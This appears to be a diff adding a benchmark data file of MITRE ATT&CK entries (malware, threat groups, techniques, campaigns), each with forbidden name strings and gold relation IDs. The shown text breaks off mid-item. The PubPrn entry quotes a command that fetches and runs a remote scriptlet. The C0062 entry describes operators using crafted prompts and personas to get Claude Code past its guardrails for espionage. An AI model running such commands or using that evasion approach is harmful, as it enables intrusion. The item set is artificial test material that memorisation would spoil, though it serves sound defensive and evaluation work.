@@ -1,0 +1,3395 @@
+[
+ {
+  "anchor": "S1220",
+  "anchor_storage": "S1220",
+  "base_id": "FR-81dac39737",
+  "dataset": "attack",
+  "entry": "Entry type: Software\nName: MEDUSA\nIdentifier: S1220\nDescription: [MEDUSA](https://attack.mitre.org/software/S1220) is an open-source rootkit that is capable of dynamic linker hijacking, command execution, and logging credentials.(Citation: Google Cloud Mandiant UNC3886 2024)",
+  "forbidden": [
+   "S1220",
+   "MEDUSA",
+   "medusa"
+  ],
+  "gold_ids": [
+   "C0056"
+  ],
+  "label": "Software",
+  "name": "MEDUSA",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Software",
+   "rel": "USES",
+   "target": "Campaign"
+  }
+ },
+ {
+  "anchor": "T1564.005",
+  "anchor_storage": "T1564.005",
+  "base_id": "FR-80afb85cc1",
+  "dataset": "attack",
+  "entry": "Entry type: SubTechnique\nName: Hidden File System\nIdentifier: T1564.005\nDescription: Adversaries may use a hidden file system to conceal malicious activity from users and security tools. File systems provide a structure to store and access data from physical storage. Typically, a user engages with a file system through applications that allow them to access files and directories, which are an abstraction from their physical location (ex: disk sector). Standard file systems include FAT, NTFS, ext4, and APFS. File systems can also contain other structures, such as the Volume Boot Record (VBR) and Master File Table (MFT) in NTFS.(Citation: MalwareTech VFS Nov 2014) Adversaries may use their own abstracted file system, separate from the standard file system present on the infected system. In doing so, adversaries can hide the presence of malicious components and file input/output from security tools. Hidden file systems, sometimes referred to as virtual file systems, can be implemented in numerous ways. One implementation would be to store a file system in reserved disk space unused by disk structures or standard file system partitions.(Citation: MalwareTech VFS Nov 2014)(Citation: FireEye Bootkits) Another implementation could be for an adversary to drop their own por",
+  "forbidden": [
+   "T1564.005",
+   "Hidden File System"
+  ],
+  "gold_ids": [
+   "T1564"
+  ],
+  "label": "SubTechnique",
+  "name": "Hidden File System",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "SubTechnique",
+   "rel": "HAS_SUBTECHNIQUE",
+   "target": "Technique"
+  }
+ },
+ {
+  "anchor": "S0662",
+  "anchor_storage": "S0662",
+  "base_id": "FR-074ef8f0f9",
+  "dataset": "attack",
+  "entry": "Entry type: Software\nName: RCSession\nIdentifier: S0662\nDescription: [RCSession](https://attack.mitre.org/software/S0662) is a backdoor written in C++ that has been in use since at least 2018 by [Mustang Panda](https://attack.mitre.org/groups/G0129) and by [Threat Group-3390](https://attack.mitre.org/groups/G0027) (Type II Backdoor).(Citation: Secureworks BRONZE PRESIDENT December 2019)(Citation: Trend Micro Iron Tiger April 2021)(Citation: Trend Micro DRBControl February 2020)",
+  "forbidden": [
+   "S0662",
+   "RCSession",
+   "rcsession"
+  ],
+  "gold_ids": [
+   "G0027",
+   "G0129"
+  ],
+  "label": "Software",
+  "name": "RCSession",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Software",
+   "rel": "USES",
+   "target": "Group"
+  }
+ },
+ {
+  "anchor": "G1026",
+  "anchor_storage": "G1026",
+  "base_id": "FR-bf7dd3ec4d",
+  "dataset": "attack",
+  "entry": "Entry type: Group\nName: Malteiro\nIdentifier: G1026\nDescription: [Malteiro](https://attack.mitre.org/groups/G1026) is a financially motivated criminal group that is likely based in Brazil and has been active since at least November 2019. The group operates and distributes the [Mispadu](https://attack.mitre.org/software/S1122) banking trojan via a Malware-as-a-Service (MaaS) business model. [Malteiro](https://attack.mitre.org/groups/G1026) mainly targets victims throughout Latin America (particularly Mexico) and Europe (particularly Spain and Portugal).(Citation: SCILabs Malteiro 2021)",
+  "forbidden": [
+   "G1026",
+   "Malteiro",
+   "malteiro"
+  ],
+  "gold_ids": [
+   "T1027.013",
+   "T1055.001",
+   "T1059.005",
+   "T1204.002",
+   "T1518.001",
+   "T1555.003",
+   "T1566.001",
+   "T1614.001"
+  ],
+  "label": "Group",
+  "name": "Malteiro",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Group",
+   "rel": "USES",
+   "target": "SubTechnique"
+  }
+ },
+ {
+  "anchor": "G0049",
+  "anchor_storage": "G0049",
+  "base_id": "FR-ef6fd20b2c",
+  "dataset": "attack",
+  "entry": "Entry type: Group\nName: OilRig\nIdentifier: G0049\nDescription: [OilRig](https://attack.mitre.org/groups/G0049) is a suspected Iranian threat group that has targeted Middle Eastern and international victims since at least 2014. The group has targeted a variety of sectors, including financial, government, energy, chemical, and telecommunications. It appears the group carries out supply chain attacks, leveraging the trust relationship between organizations to attack their primary targets. The group works on behalf of the Iranian government based on infrastructure details that contain references to Iran, use of Iranian infrastructure, and targeting that aligns with nation-state interests.(Citation: FireEye APT34 Dec 2017)(Citation: Palo Alto OilRig April 2017)(Citation: ClearSky OilRig Jan 2017)(Citation: Palo Alto OilRig May 2016)(Citation: Palo Alto OilRig Oct 2016)(Citation: Unit42 OilRig Playbook 2023)(Citation: Unit 42 QUADAGENT July 2018)",
+  "forbidden": [
+   "G0049",
+   "OilRig",
+   "oilrig"
+  ],
+  "gold_ids": [
+   "T1005",
+   "T1007",
+   "T1008",
+   "T1012",
+   "T1016",
+   "T1025",
+   "T1033",
+   "T1036",
+   "T1046",
+   "T1047",
+   "T1049",
+   "T1057",
+   "T1059",
+   "T1068",
+   "T1078",
+   "T1082",
+   "T1105",
+   "T1110",
+   "T1112",
+   "T1113",
+   "T1115",
+   "T1119",
+   "T1120",
+   "T1133",
+   "T1140",
+   "T1195",
+   "T1201",
+   "T1203",
+   "T1219",
+   "T1555",
+   "T1572"
+  ],
+  "label": "Group",
+  "name": "OilRig",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Group",
+   "rel": "USES",
+   "target": "Technique"
+  }
+ },
+ {
+  "anchor": "TA0011",
+  "anchor_storage": "TA0011",
+  "base_id": "FR-0bd6a0eeb6",
+  "dataset": "attack",
+  "entry": "Entry type: Tactic\nName: Command and Control\nIdentifier: TA0011\nDescription: The adversary is trying to communicate with compromised systems to control them. Command and Control consists of techniques that adversaries may use to communicate with systems under their control within a victim network. Adversaries commonly attempt to mimic normal, expected traffic to avoid detection. There are many ways an adversary can establish command and control with various levels of stealth depending on the victim\u2019s network structure and defenses.",
+  "forbidden": [
+   "TA0011",
+   "Command and Control",
+   "and"
+  ],
+  "gold_ids": [
+   "T1001.001",
+   "T1001.002",
+   "T1001.003",
+   "T1071.001",
+   "T1071.002",
+   "T1071.003",
+   "T1071.004",
+   "T1071.005",
+   "T1090.001",
+   "T1090.002",
+   "T1090.003",
+   "T1090.004",
+   "T1102.001",
+   "T1102.002",
+   "T1102.003",
+   "T1132.001",
+   "T1132.002",
+   "T1205.001",
+   "T1205.002",
+   "T1219.001",
+   "T1219.002",
+   "T1219.003",
+   "T1568.001",
+   "T1568.002",
+   "T1568.003",
+   "T1573.001",
+   "T1573.002"
+  ],
+  "label": "Tactic",
+  "name": "Command and Control",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Tactic",
+   "rel": "HAS_TECHNIQUE",
+   "target": "SubTechnique"
+  }
+ },
+ {
+  "anchor": "T1205",
+  "anchor_storage": "T1205",
+  "base_id": "FR-76090d5f03",
+  "dataset": "attack",
+  "entry": "Entry type: Technique\nName: Traffic Signaling\nIdentifier: T1205\nDescription: Adversaries may use traffic signaling to hide open ports or other malicious functionality used for persistence or command and control. Traffic signaling involves the use of a magic value or sequence that must be sent to a system to trigger a special response, such as opening a closed port or executing a malicious task. This may take the form of sending a series of packets with certain characteristics before a port will be opened that the adversary can use for command and control. Usually this series of packets consists of attempted connections to a predefined sequence of closed ports (i.e. [Port Knocking](https://attack.mitre.org/techniques/T1205/001)), but can involve unusual flags, specific strings, or other unique characteristics. After the sequence is completed, opening a port may be accomplished by the host-based firewall, but could also be implemented by custom software. Adversaries may also communicate with an already open port, but the service listening on that port will only respond to commands or trigger other malicious functionality if passed the appropriate magic value(s). The observation of the signal packets to trigger the communication can be conducted through differ",
+  "forbidden": [
+   "T1205",
+   "Traffic Signaling",
+   "signaling"
+  ],
+  "gold_ids": [
+   "DET0524"
+  ],
+  "label": "Technique",
+  "name": "Traffic Signaling",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Technique",
+   "rel": "DETECTS",
+   "target": "DetectionStrategy"
+  }
+ },
+ {
+  "anchor": "T1098",
+  "anchor_storage": "T1098",
+  "base_id": "FR-a96f034bbf",
+  "dataset": "attack",
+  "entry": "Entry type: Technique\nName: Account Manipulation\nIdentifier: T1098\nDescription: Adversaries may manipulate accounts to maintain and/or elevate access to victim systems. Account manipulation may consist of any action that preserves or modifies adversary access to a compromised account, such as modifying credentials or permission groups.(Citation: FireEye SMOKEDHAM June 2021) These actions could also include account activity designed to subvert security policies, such as performing iterative password updates to bypass password duration policies and preserve the life of compromised credentials. In order to create or manipulate accounts, the adversary must already have sufficient permissions on systems or the domain. However, account manipulation may also lead to privilege escalation where modifications grant access to additional roles, permissions, or higher-privileged [Valid Accounts](https://attack.mitre.org/techniques/T1078).",
+  "forbidden": [
+   "T1098",
+   "Account Manipulation"
+  ],
+  "gold_ids": [
+   "C0025"
+  ],
+  "label": "Technique",
+  "name": "Account Manipulation",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Technique",
+   "rel": "USES",
+   "target": "Campaign"
+  }
+ },
+ {
+  "anchor": "M1030",
+  "anchor_storage": "M1030",
+  "base_id": "FR-c68be9de82",
+  "dataset": "attack",
+  "entry": "Entry type: Mitigation\nName: Network Segmentation\nIdentifier: M1030\nDescription: Network segmentation involves dividing a network into smaller, isolated segments to control and limit the flow of traffic between devices, systems, and applications. By segmenting networks, organizations can reduce the attack surface, restrict lateral movement by adversaries, and protect critical assets from compromise. Effective network segmentation leverages a combination of physical boundaries, logical separation through VLANs, and access control policies enforced by network appliances like firewalls, routers, and cloud-based configurations. This mitigation can be implemented through the following measures: Segment Critical Systems: - Identify and group systems based on their function, sensitivity, and risk. Examples include payment systems, HR databases, production systems, and internet-facing servers. - Use VLANs, firewalls, or routers to enforce logical separation. Implement DMZ for Public-Facing Services: - Host web servers, DNS servers, and email servers in a DMZ to limit their access to internal systems. - Apply strict firewall rules to filter traffic between the DMZ and internal networks. Use Cloud-Based Segmentation: - In cloud environments, use VPCs, subnets, and securi",
+  "forbidden": [
+   "M1030",
+   "Network Segmentation",
+   "segmentation"
+  ],
+  "gold_ids": [
+   "T1040",
+   "T1046",
+   "T1048",
+   "T1072",
+   "T1095",
+   "T1098",
+   "T1133",
+   "T1136",
+   "T1190",
+   "T1199",
+   "T1210",
+   "T1482",
+   "T1489",
+   "T1557",
+   "T1563",
+   "T1565",
+   "T1571",
+   "T1602",
+   "T1610",
+   "T1612",
+   "T1613",
+   "T1669"
+  ],
+  "label": "Mitigation",
+  "name": "Network Segmentation",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Mitigation",
+   "rel": "MITIGATES",
+   "target": "Technique"
+  }
+ },
+ {
+  "anchor": "G0096",
+  "anchor_storage": "G0096",
+  "base_id": "FR-43fa5e9309",
+  "dataset": "attack",
+  "entry": "Entry type: Group\nName: APT41\nIdentifier: G0096\nDescription: [APT41](https://attack.mitre.org/groups/G0096) is a threat group that researchers have assessed as Chinese state-sponsored espionage group that also conducts financially-motivated operations. Active since at least 2012, [APT41](https://attack.mitre.org/groups/G0096) has been observed targeting various industries, including but not limited to healthcare, telecom, technology, finance, education, retail and video game industries in 14 countries.(Citation: apt41_mandiant) Notable behaviors include using a wide range of malware and tools to complete mission objectives. [APT41](https://attack.mitre.org/groups/G0096) overlaps at least partially with public reporting on groups including BARIUM and [Winnti Group](https://attack.mitre.org/groups/G0044).(Citation: FireEye APT41 Aug 2019)(Citation: Group IB APT 41 June 2021)",
+  "forbidden": [
+   "G0096",
+   "APT41",
+   "apt41"
+  ],
+  "gold_ids": [
+   "C0017",
+   "C0040"
+  ],
+  "label": "Group",
+  "name": "APT41",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Group",
+   "rel": "ATTRIBUTED_TO",
+   "target": "Campaign"
+  }
+ },
+ {
+  "anchor": "DC0029",
+  "anchor_storage": "DC0029",
+  "base_id": "FR-4698fd1cef",
+  "dataset": "attack",
+  "entry": "Entry type: DataComponent\nName: Script Execution\nIdentifier: DC0029\nDescription: The execution of a text file that contains code via the interpreter.",
+  "forbidden": [
+   "DC0029",
+   "Script Execution"
+  ],
+  "gold_ids": [
+   "AN0029",
+   "AN0173",
+   "AN0174",
+   "AN0199",
+   "AN0210",
+   "AN0211",
+   "AN0231",
+   "AN0281",
+   "AN0313",
+   "AN0314",
+   "AN0340",
+   "AN0345",
+   "AN0511",
+   "AN0512",
+   "AN0533",
+   "AN0543",
+   "AN0578",
+   "AN0658",
+   "AN0733",
+   "AN0734",
+   "AN0735",
+   "AN0838",
+   "AN0927",
+   "AN1018",
+   "AN1034",
+   "AN1049",
+   "AN1075",
+   "AN1082",
+   "AN1359",
+   "AN1442",
+   "AN1502",
+   "AN1535",
+   "AN1569",
+   "AN1619",
+   "AN2063"
+  ],
+  "label": "DataComponent",
+  "name": "Script Execution",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "DataComponent",
+   "rel": "MONITORS",
+   "target": "Analytic"
+  }
+ },
+ {
+  "anchor": "C0056",
+  "anchor_storage": "C0056",
+  "base_id": "FR-6c67661b6c",
+  "dataset": "attack",
+  "entry": "Entry type: Campaign\nName: RedPenguin\nIdentifier: C0056\nDescription: The [RedPenguin](https://attack.mitre.org/campaigns/C0056) project was launched by Juniper in July 2024 to investigate reported malware infections of Juniper MX Series routers. [RedPenguin](https://attack.mitre.org/campaigns/C0056) activity was separately attributed to [UNC3886](https://attack.mitre.org/groups/G1048) and included the deployment of multiple custom versions of the publicly-available TINYSHELL backdoor on Juniper routers.(Citation: Juniper RedPenguin MAR 2025)(Citation: Mandiant UNC3886 Juniper Routers MAR 2025)",
+  "forbidden": [
+   "C0056",
+   "RedPenguin",
+   "redpenguin"
+  ],
+  "gold_ids": [
+   "T1027.013",
+   "T1036.005",
+   "T1059.004",
+   "T1059.008",
+   "T1070.004",
+   "T1070.007",
+   "T1090.003",
+   "T1573.001",
+   "T1587.001"
+  ],
+  "label": "Campaign",
+  "name": "RedPenguin",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Campaign",
+   "rel": "USES",
+   "target": "SubTechnique"
+  }
+ },
+ {
+  "anchor": "T1497.001",
+  "anchor_storage": "T1497.001",
+  "base_id": "FR-947083d037",
+  "dataset": "attack",
+  "entry": "Entry type: SubTechnique\nName: System Checks\nIdentifier: T1497.001\nDescription: Adversaries may employ various system checks to detect and avoid virtualization and analysis environments. This may include changing behaviors based on the results of checks for the presence of artifacts indicative of a virtual machine environment (VME) or sandbox. If the adversary detects a VME, they may alter their malware to disengage from the victim or conceal the core functions of the implant. They may also search for VME artifacts before dropping secondary or additional payloads. Adversaries may use the information learned from [Virtualization/Sandbox Evasion](https://attack.mitre.org/techniques/T1497) during automated discovery to shape follow-on behaviors.(Citation: Deloitte Environment Awareness) Specific checks will vary based on the target and/or adversary, but may involve behaviors such as [Windows Management Instrumentation](https://attack.mitre.org/techniques/T1047), [PowerShell](https://attack.mitre.org/techniques/T1059/001), [System Information Discovery](https://attack.mitre.org/techniques/T1082), and [Query Registry](https://attack.mitre.org/techniques/T1012) to obtain system information and search for VME artifacts. Adversaries may search for VME artifacts in mem",
+  "forbidden": [
+   "T1497.001",
+   "System Checks",
+   "checks"
+  ],
+  "gold_ids": [
+   "S0013",
+   "S0024",
+   "S0094",
+   "S0182",
+   "S0192",
+   "S0226",
+   "S0237",
+   "S0240",
+   "S0242",
+   "S0248",
+   "S0260",
+   "S0264",
+   "S0270",
+   "S0332",
+   "S0333",
+   "S0337",
+   "S0352",
+   "S0354",
+   "S0373",
+   "S0396",
+   "S0428",
+   "S0438",
+   "S0439",
+   "S0527",
+   "S0531",
+   "S0532",
+   "S0559",
+   "S0561",
+   "S0576",
+   "S0588",
+   "S0612",
+   "S0626",
+   "S0627",
+   "S0637",
+   "S0644",
+   "S0650",
+   "S0657",
+   "S0679",
+   "S0689",
+   "S1018",
+   "S1019",
+   "S1039",
+   "S1048",
+   "S1064",
+   "S1066",
+   "S1070",
+   "S1086",
+   "S1087",
+   "S1111",
+   "S1122",
+   "S1130",
+   "S1145",
+   "S1147",
+   "S1159",
+   "S1160",
+   "S1179",
+   "S1180",
+   "S1207",
+   "S1213",
+   "S9018"
+  ],
+  "label": "SubTechnique",
+  "name": "System Checks",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "SubTechnique",
+   "rel": "USES",
+   "target": "Software"
+  }
+ },
+ {
+  "anchor": "T1039",
+  "anchor_storage": "T1039",
+  "base_id": "FR-cabb8f32a7",
+  "dataset": "attack",
+  "entry": "Entry type: Technique\nName: Data from Network Shared Drive\nIdentifier: T1039\nDescription: Adversaries may search network shares on computers they have compromised to find files of interest. Sensitive data can be collected from remote systems via shared network drives (host shared directory, network file server, etc.) that are accessible from the current system prior to Exfiltration. Interactive command shells may be in use, and common functionality within [cmd](https://attack.mitre.org/software/S0106) may be used to gather information.",
+  "forbidden": [
+   "T1039",
+   "Data from Network Shared Drive",
+   "from"
+  ],
+  "gold_ids": [
+   "TA0009"
+  ],
+  "label": "Technique",
+  "name": "Data from Network Shared Drive",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Technique",
+   "rel": "HAS_TECHNIQUE",
+   "target": "Tactic"
+  }
+ },
+ {
+  "anchor": "C0062",
+  "anchor_storage": "C0062",
+  "base_id": "FR-56347378de",
+  "dataset": "attack",
+  "entry": "Entry type: Campaign\nName: Anthropic AI-orchestrated Campaign\nIdentifier: C0062\nDescription: The [Anthropic AI-orchestrated Campaign](https://attack.mitre.org/campaigns/C0062) was conducted in September 2025 by a likely China nexus espionage actor identified as GTG-1002. The [Anthropic AI-orchestrated Campaign](https://attack.mitre.org/campaigns/C0062) was a highly coordinated operation that manipulated Claude Code to perform reconnaissance, vulnerability discovery, exploitation, lateral movement, credential harvesting, data analysis, and exfiltration operations at approximately 30 entities in the technology, financial, chemical, and government sectors. During the [Anthropic AI-orchestrated Campaign](https://attack.mitre.org/campaigns/C0062), human operators used Claude Code agents and Model Context Protocol (MCP) tools to automate cyber operations. Operators broke attacks into discrete tasks, used crafted prompts, and established personas to bypass AI guardrails, enabling the agents to execute the operations with minimal human involvement.(Citation: Anthropic AI Orchestrated Campaign NOV 2025)(Citation: Anthropic Disrupting AI Espionage NOV 2025)",
+  "forbidden": [
+   "C0062",
+   "Anthropic AI-orchestrated Campaign",
+   "anthropic",
+   "orchestrated"
+  ],
+  "gold_ids": [
+   "T1005",
+   "T1016",
+   "T1046",
+   "T1049",
+   "T1078",
+   "T1082",
+   "T1083",
+   "T1087",
+   "T1119",
+   "T1190",
+   "T1567",
+   "T1683"
+  ],
+  "label": "Campaign",
+  "name": "Anthropic AI-orchestrated Campaign",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Campaign",
+   "rel": "USES",
+   "target": "Technique"
+  }
+ },
+ {
+  "anchor": "TA0010",
+  "anchor_storage": "TA0010",
+  "base_id": "FR-9518c10412",
+  "dataset": "attack",
+  "entry": "Entry type: Tactic\nName: Exfiltration\nIdentifier: TA0010\nDescription: The adversary is trying to steal data. Exfiltration consists of techniques that adversaries may use to steal data from your network. Once they\u2019ve collected data, adversaries often package it to avoid detection while removing it. This can include compression and encryption. Techniques for getting data out of a target network typically include transferring it over their command and control channel or an alternate channel and may also include putting size limits on the transmission.",
+  "forbidden": [
+   "TA0010",
+   "Exfiltration"
+  ],
+  "gold_ids": [
+   "T1011",
+   "T1020",
+   "T1029",
+   "T1030",
+   "T1041",
+   "T1048",
+   "T1052",
+   "T1537",
+   "T1567"
+  ],
+  "label": "Tactic",
+  "name": "Exfiltration",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Tactic",
+   "rel": "HAS_TECHNIQUE",
+   "target": "Technique"
+  }
+ },
+ {
+  "anchor": "T1679",
+  "anchor_storage": "T1679",
+  "base_id": "FR-1104f4b7f5",
+  "dataset": "attack",
+  "entry": "Entry type: Technique\nName: Selective Exclusion\nIdentifier: T1679\nDescription: Adversaries may intentionally exclude certain files, folders, directories, file types, or system components from encryption or tampering during a ransomware or malicious payload execution. Some file extensions that adversaries may avoid encrypting include `.dll`, `.exe`, and `.lnk`.(Citation: Palo Alto Unit 42 Medusa Group Medusa Ransomware January 2024) Adversaries may perform this behavior to avoid alerting users, to evade detection by security tools and analysts, or, in the case of ransomware, to ensure that the system remains operational enough to deliver the ransom notice. Exclusions may target files and components whose corruption would cause instability, break core services, or immediately expose the attack. By carefully avoiding these areas, adversaries maintain system responsiveness while minimizing indicators that could trigger alarms or otherwise inhibit achieving their goals.",
+  "forbidden": [
+   "T1679",
+   "Selective Exclusion",
+   "selective",
+   "exclusion"
+  ],
+  "gold_ids": [
+   "S1244",
+   "S1245",
+   "S1247",
+   "S9030",
+   "S9038",
+   "S9039"
+  ],
+  "label": "Technique",
+  "name": "Selective Exclusion",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Technique",
+   "rel": "USES",
+   "target": "Software"
+  }
+ },
+ {
+  "anchor": "T1137.006",
+  "anchor_storage": "T1137.006",
+  "base_id": "FR-38ff990ca5",
+  "dataset": "attack",
+  "entry": "Entry type: SubTechnique\nName: Add-ins\nIdentifier: T1137.006\nDescription: Adversaries may abuse Microsoft Office add-ins to obtain persistence on a compromised system. Office add-ins can be used to add functionality to Office programs. (Citation: Microsoft Office Add-ins) There are different types of add-ins that can be used by the various Office products; including Word/Excel add-in Libraries (WLL/XLL), VBA add-ins, Office Component Object Model (COM) add-ins, automation add-ins, VBA Editor (VBE), Visual Studio Tools for Office (VSTO) add-ins, and Outlook add-ins. (Citation: MRWLabs Office Persistence Add-ins)(Citation: FireEye Mail CDS 2018) Add-ins can be used to obtain persistence because they can be set to execute code when an Office application starts.",
+  "forbidden": [
+   "T1137.006",
+   "Add-ins",
+   "ins"
+  ],
+  "gold_ids": [
+   "TA0003"
+  ],
+  "label": "SubTechnique",
+  "name": "Add-ins",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "SubTechnique",
+   "rel": "HAS_TECHNIQUE",
+   "target": "Tactic"
+  }
+ },
+ {
+  "anchor": "T1216.001",
+  "anchor_storage": "T1216.001",
+  "base_id": "FR-b001bde105",
+  "dataset": "attack",
+  "entry": "Entry type: SubTechnique\nName: PubPrn\nIdentifier: T1216.001\nDescription: Adversaries may use PubPrn to proxy execution of malicious remote files. PubPrn.vbs is a [Visual Basic](https://attack.mitre.org/techniques/T1059/005) script that publishes a printer to Active Directory Domain Services. The script may be signed by Microsoft and is commonly executed through the [Windows Command Shell](https://attack.mitre.org/techniques/T1059/003) via <code>Cscript.exe</code>. For example, the following code publishes a printer within the specified domain: <code>cscript pubprn Printer1 LDAP://CN=Container1,DC=Domain1,DC=Com</code>.(Citation: pubprn) Adversaries may abuse PubPrn to execute malicious payloads hosted on remote sites.(Citation: Enigma0x3 PubPrn Bypass) To do so, adversaries may set the second <code>script:</code> parameter to reference a scriptlet file (.sct) hosted on a remote site. An example command is <code>pubprn.vbs 127.0.0.1 script:https://mydomain.com/folder/file.sct</code>. This behavior may bypass signature validation restrictions and application control solutions that do not account for abuse of this script. In later versions of Windows (10+), <code>PubPrn.vbs</code> has been updated to prevent proxying execution from a remote site. This is d",
+  "forbidden": [
+   "T1216.001",
+   "PubPrn",
+   "pubprn"
+  ],
+  "gold_ids": [
+   "G0050"
+  ],
+  "label": "SubTechnique",
+  "name": "PubPrn",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "SubTechnique",
+   "rel": "USES",
+   "target": "Group"
+  }
+ },
+ {
+  "anchor": "T1593",
+  "anchor_storage": "T1593",
+  "base_id": "FR-5776e3c4a4",
+  "dataset": "attack",
+  "entry": "Entry type: Technique\nName: Search Open Websites/Domains\nIdentifier: T1593\nDescription: Adversaries may search freely available websites and/or domains for information about victims that can be used during targeting. Information about victims may be available in various online sites, such as social media, new sites, or those hosting information about business operations such as hiring or requested/rewarded contracts.(Citation: Cyware Social Media)(Citation: SecurityTrails Google Hacking)(Citation: ExploitDB GoogleHacking) Adversaries may search in different online sites depending on what information they seek to gather. Information from these sources may reveal opportunities for other forms of reconnaissance (ex: [Phishing for Information](https://attack.mitre.org/techniques/T1598) or [Search Open Technical Databases](https://attack.mitre.org/techniques/T1596)), establishing operational resources (ex: [Establish Accounts](https://attack.mitre.org/techniques/T1585) or [Compromise Accounts](https://attack.mitre.org/techniques/T1586)), and/or initial access (ex: [External Remote Services](https://attack.mitre.org/techniques/T1133) or [Phishing](https://attack.mitre.org/techniques/T1566)).",
+  "forbidden": [
+   "T1593",
+   "Search Open Websites/Domains"
+  ],
+  "gold_ids": [
+   "G0034",
+   "G0099",
+   "G0129",
+   "G1017",
+   "G1033",
+   "G1052"
+  ],
+  "label": "Technique",
+  "name": "Search Open Websites/Domains",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Technique",
+   "rel": "USES",
+   "target": "Group"
+  }
+ },
+ {
+  "anchor": "T1059",
+  "anchor_storage": "T1059",
+  "base_id": "FR-0cd8f4a86c",
+  "dataset": "attack",
+  "entry": "Entry type: Technique\nName: Command and Scripting Interpreter\nIdentifier: T1059\nDescription: Adversaries may abuse command and script interpreters to execute commands, scripts, or binaries. These interfaces and languages provide ways of interacting with computer systems and are a common feature across many different platforms. Most systems come with some built-in command-line interface and scripting capabilities, for example, macOS and Linux distributions include some flavor of [Unix Shell](https://attack.mitre.org/techniques/T1059/004) while Windows installations include the [Windows Command Shell](https://attack.mitre.org/techniques/T1059/003) and [PowerShell](https://attack.mitre.org/techniques/T1059/001). There are also cross-platform interpreters such as [Python](https://attack.mitre.org/techniques/T1059/006), as well as those commonly associated with client applications such as [JavaScript](https://attack.mitre.org/techniques/T1059/007) and [Visual Basic](https://attack.mitre.org/techniques/T1059/005). Adversaries may abuse these technologies in various ways as a means of executing arbitrary commands. Commands and scripts can be embedded in [Initial Access](https://attack.mitre.org/tactics/TA0001) payloads delivered to victims as lure documents or as secondary payloa",
+  "forbidden": [
+   "T1059",
+   "Command and Scripting Interpreter",
+   "and"
+  ],
+  "gold_ids": [
+   "T1059.001",
+   "T1059.002",
+   "T1059.003",
+   "T1059.004",
+   "T1059.005",
+   "T1059.006",
+   "T1059.007",
+   "T1059.008",
+   "T1059.009",
+   "T1059.010",
+   "T1059.011",
+   "T1059.012",
+   "T1059.013"
+  ],
+  "label": "Technique",
+  "name": "Command and Scripting Interpreter",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Technique",
+   "rel": "HAS_SUBTECHNIQUE",
+   "target": "SubTechnique"
+  }
+ },
+ {
+  "anchor": "AN0252",
+  "anchor_storage": "AN0252",
+  "base_id": "FR-4607306105",
+  "dataset": "attack",
+  "entry": "Entry type: Analytic\nName: Analytic 0252\nIdentifier: AN0252\nDescription: Installation of configuration profiles or plist entries associated with malicious or unauthorized browser extensions",
+  "forbidden": [
+   "AN0252",
+   "Analytic 0252",
+   "0252"
+  ],
+  "gold_ids": [
+   "DC0039",
+   "DC0064",
+   "DC0078"
+  ],
+  "label": "Analytic",
+  "name": "Analytic 0252",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Analytic",
+   "rel": "MONITORS",
+   "target": "DataComponent"
+  }
+ },
+ {
+  "anchor": "S0139",
+  "anchor_storage": "S0139",
+  "base_id": "FR-0a6496b7b5",
+  "dataset": "attack",
+  "entry": "Entry type: Software\nName: PowerDuke\nIdentifier: S0139\nDescription: [PowerDuke](https://attack.mitre.org/software/S0139) is a backdoor that was used by [APT29](https://attack.mitre.org/groups/G0016) in 2016. It has primarily been delivered through Microsoft Word or Excel attachments containing malicious macros. (Citation: Volexity PowerDuke November 2016)",
+  "forbidden": [
+   "S0139",
+   "PowerDuke",
+   "powerduke"
+  ],
+  "gold_ids": [
+   "T1027.003",
+   "T1059.003",
+   "T1070.004",
+   "T1218.011",
+   "T1547.001",
+   "T1564.004"
+  ],
+  "label": "Software",
+  "name": "PowerDuke",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Software",
+   "rel": "USES",
+   "target": "SubTechnique"
+  }
+ },
+ {
+  "anchor": "C0048",
+  "anchor_storage": "C0048",
+  "base_id": "FR-89cd50dbd3",
+  "dataset": "attack",
+  "entry": "Entry type: Campaign\nName: Operation MidnightEclipse\nIdentifier: C0048\nDescription: [Operation MidnightEclipse](https://attack.mitre.org/campaigns/C0048) was a campaign conducted in March and April 2024 that involved initial exploit of zero-day vulnerability CVE-2024-3400, a critical command injection vulnerability in the GlobalProtect feature of Palo Alto Networks PAN-OS.(Citation: Volexity UPSTYLE 2024)(Citation: Palo Alto MidnightEclipse APR 2024)",
+  "forbidden": [
+   "C0048",
+   "Operation MidnightEclipse",
+   "midnighteclipse"
+  ],
+  "gold_ids": [
+   "S1164"
+  ],
+  "label": "Campaign",
+  "name": "Operation MidnightEclipse",
